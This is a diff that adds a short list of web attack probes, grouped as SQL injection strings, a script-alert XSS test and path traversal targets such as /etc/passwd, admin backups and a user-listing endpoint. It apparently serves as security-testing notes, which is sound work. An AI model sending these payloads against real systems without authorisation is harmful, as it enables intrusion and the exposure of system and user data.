@@ -1,0 +1,13 @@
+SQL Injection: 
+/api/v1/search?q=' OR 1=1--
+' OR '1'='1
+
+
+XSS: 
+<script>alert(1)</script> in forms
+
+
+Path Traversal: 
+/../../etc/passwd
+/admin/backup
+/api/v1/users/all
